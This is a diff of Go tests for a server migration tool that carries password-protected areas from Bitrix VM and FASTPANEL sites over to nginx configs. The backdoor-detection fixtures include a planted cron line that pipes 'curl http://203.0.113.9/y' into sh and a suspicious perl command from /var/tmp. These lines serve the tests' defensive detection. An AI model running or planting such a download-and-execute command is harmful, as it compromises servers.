@@ -440,8 +440,13 @@ func TestForeignHelpers(t *testing.T) {
 	if len(accs) != 2 || accs[0] != (msmtpAccount{name: "s1", host: "smtp.example.com", port: "587", from: "a@example.com"}) || accs[1] != (msmtpAccount{name: "default", host: "smtp.example.com", port: "587", from: "c@example.com"}) {
 		t.Errorf("msmtprc: %+v", accs)
 	}
-	if rules := htaccessLines("./.htaccess:3:  RewriteRule ^(.*)$ /bitrix/urlrewrite.php [L]\n./a/.htaccess:1:Redirect 301 /x /y\nbroken line\n./b:x:y\n"); len(rules) != 1 || rules[0] != "a/.htaccess:1: Redirect 301 /x /y" {
+	rules, closing := htaccessLines("./.htaccess:3:  RewriteRule ^(.*)$ /bitrix/urlrewrite.php [L]\n./a/.htaccess:1:Redirect 301 /x /y\nbroken line\n./b:x:y\n" +
+		"./c/.htaccess:1:AuthType Basic\n./c/.htaccess:4:  require valid-user\n./d/.htaccess:1:Deny from all\n./e/.htaccess:1:Require all granted\n./f/.htaccess:1:Require not ip 192.0.2.1\n")
+	if len(rules) != 1 || rules[0] != "a/.htaccess:1: Redirect 301 /x /y" {
 		t.Errorf("htaccessLines: %q", rules)
+	}
+	if got, want := strings.Join(closing, "|"), "c/.htaccess:1: AuthType Basic|c/.htaccess:4: require valid-user|d/.htaccess:1: Deny from all|f/.htaccess:1: Require not ip 192.0.2.1"; got != want {
+		t.Errorf("lines that keep visitors out: %q", got)
 	}
 	for cmd, want := range map[string]bool{
 		"perl /var/tmp/LLVPnNU":                     true,
@@ -585,7 +590,9 @@ func TestMigrationFromBitrixVM(t *testing.T) {
 		"./.htaccess:18:  RewriteRule ^(.*)$ /bitrix/urlrewrite.php [L]\n" +
 		"./.htaccess:19:  RewriteRule .* - [E=REMOTE_USER:%{HTTP:Authorization}]\n" +
 		"./catalog/.htaccess:2:RewriteRule ^item-([0-9]+)$ detail.php?id=$1 [L]\n" +
-		"./catalog/.htaccess:3:php_value memory_limit 512M\n"
+		"./catalog/.htaccess:3:php_value memory_limit 512M\n" +
+		"./stat/.htaccess:1:AuthType Basic\n" +
+		"./stat/.htaccess:4:Require valid-user\n"
 	// The system crontabs: a job of bitrix, root's job on the site, the
 	// system's own maintenance, a planted line of another user and a file
 	// cron passes by.
@@ -714,6 +721,7 @@ func TestMigrationFromBitrixVM(t *testing.T) {
 		"cron jobs moved from /etc/crontab and /etc/cron.d: 2", "/etc/crontab (bitrix): */10 * * * * php -f " + mainDir + "/bitrix/tools/backup.php", "/etc/cron.d/bx_sitemap (root): 30 4 * * * php " + mainDir + "/sitemap.php",
 		`/etc/cron.d/bx_sitemap: the job "*/2 * * * * curl -s http://203.0.113.9/y | sh" of nobody looks like a planted backdoor`,
 		"site main.example.com: Apache on the source ran these .htaccess rules", "mp site nginx main.example.com --set <file>",
+		"site main.example.com: Apache on the source keeps visitors out with these .htaccess lines", "\n    stat/.htaccess:1: AuthType Basic\n    stat/.htaccess:4: Require valid-user\n",
 		"\n    .htaccess:7: Redirect 301 /old-catalog/ /catalog/\n    catalog/.htaccess:2: RewriteRule ^item-([0-9]+)$ detail.php?id=$1 [L]\n    catalog/.htaccess:3: php_value memory_limit 512M",
 		"/home/bitrix/.msmtprc (account default): smtp.example.com:587, from shop@example.com", "mail() of the sites goes to /usr/sbin/sendmail",
 		"mp site set main.example.com --default-tls",
@@ -871,6 +879,9 @@ func TestMigrationFromFastpanel(t *testing.T) {
 		`INSERT INTO panel_account VALUES (7, 'shop', '/var/www/shop/data', 1, 0), (8, 'other', '/var/www/other/data', 0, 0)`,
 		`CREATE TABLE site (id INTEGER PRIMARY KEY, domain TEXT, index_dir TEXT, https_redirect NUMERIC, http2 NUMERIC, certificate_id INTEGER, status TEXT, manual_changes NUMERIC, owner_id INTEGER)`,
 		`INSERT INTO site VALUES (11, 'Shop.Example.com', '/var/www/shop/data/www/shop.example.com/public', 1, 1, 3, 'active', 0, 7), (12, 'blog.example.com', '/var/www/shop/data/www/blog.example.com', 0, 0, 4, 'active', 1, 7), (13, 'x.example.com', '', 0, 0, NULL, 'active', 0, 8)`,
+		// A site closed with a password; an older FASTPANEL has no such column.
+		`ALTER TABLE site ADD COLUMN http_auth NUMERIC`,
+		`UPDATE site SET http_auth=1 WHERE id=12`,
 		`CREATE TABLE virtualhost_aliases (id INTEGER PRIMARY KEY, name TEXT, site_id INTEGER)`,
 		`INSERT INTO virtualhost_aliases VALUES (1, 'www.shop.example.com', 11), (2, 'old.example.com', 11)`,
 		`CREATE TABLE website_backends (id INTEGER PRIMARY KEY, frontend_id INTEGER, main NUMERIC, handler TEXT, handler_version TEXT, type TEXT, addr TEXT, port INTEGER)`,
@@ -892,6 +903,7 @@ func TestMigrationFromFastpanel(t *testing.T) {
     deny all;
   }
   location ~ \.php$ { allow 185.253.8.0/24; deny all; }
+  location /stat/ { auth_basic "stat"; auth_basic_user_file /etc/nginx/stat.passwd; }
 }'), (2, 12, 'server { location / { allow 10.0.0.0/8; } }')`,
 		`CREATE TABLE mailboxes (id INTEGER PRIMARY KEY, owner_id INTEGER)`,
 		`INSERT INTO mailboxes VALUES (1, 7), (2, 7)`,
@@ -968,7 +980,7 @@ func TestMigrationFromFastpanel(t *testing.T) {
 			Cron  []struct{ Command string }
 			Notes []string
 		} `json:"bundle"`
-		Conflicts []struct{ Text string }
+		Conflicts, Warnings []struct{ Text string }
 	}
 	// blog.example.com arrives in the nginx + Apache mode: without Apache here
 	// the plan refuses and says what to install.
@@ -998,8 +1010,19 @@ func TestMigrationFromFastpanel(t *testing.T) {
 	if blog.Domain != "blog.example.com" || blog.Mode != "apache" || blog.PHPVersion != "8.4" || blog.Preset != "" || blog.Docroot != "" || len(blog.AllowFrom) != 0 || blog.HTTP2 {
 		t.Errorf("blog: %+v", blog)
 	}
-	if len(b.SiteNginx) != 0 {
-		t.Errorf("сгенерированный конфиг FASTPANEL не должен ехать как свои директивы: %+v", b.SiteNginx)
+	// The generated config does not come as custom directives; the password
+	// of a closed site does, for an administrator to put in place.
+	password := "auth_basic \"closed site\";\nauth_basic_user_file " + target.s.cfg.WWWRoot + "/shop2/data/www/blog.example.com/.httpauth;\n"
+	if len(b.SiteNginx) != 1 || !strings.HasSuffix(b.SiteNginx["blog.example.com"], password) {
+		t.Errorf("свои директивы: %q", b.SiteNginx)
+	}
+	if !hasNote(b.Notes, "site shop.example.com: its nginx config in FASTPANEL asks for a password (auth_basic), which does not come along") {
+		t.Errorf("закрытая паролем часть сайта не упомянута: %q", b.Notes)
+	}
+	if !slices.ContainsFunc(plan.Warnings, func(w struct{ Text string }) bool {
+		return strings.Contains(w.Text, "blog.example.com.d/custom.conf.migrated") && strings.Contains(w.Text, "until they are applied, everybody can open it here")
+	}) {
+		t.Errorf("предупреждения: %+v", plan.Warnings)
 	}
 	var manualNote bool
 	for _, n := range b.Notes {
@@ -1044,6 +1067,12 @@ func TestMigrationFromFastpanel(t *testing.T) {
 	}
 	if _, err := target.db.GetSiteByDomain(target.ctx, "blog.example.com"); err != nil {
 		t.Errorf("blog не приехал: %v", err)
+	}
+	if c, ok := target.agent.FileContaining("blog.example.com.d/custom.conf.migrated"); !ok || !strings.HasSuffix(c, password) {
+		t.Errorf("пароль сайта для администратора: %v %q", ok, c)
+	}
+	if log := target.lastJobLog("migrate.run"); !strings.Contains(log, "warning: ") || !strings.Contains(log, "until they are applied, everybody can open it here") {
+		t.Errorf("журнал не говорит об открытом сайте:\n%s", log)
 	}
 	var hashed bool
 	for _, sql := range mysqlSQL {
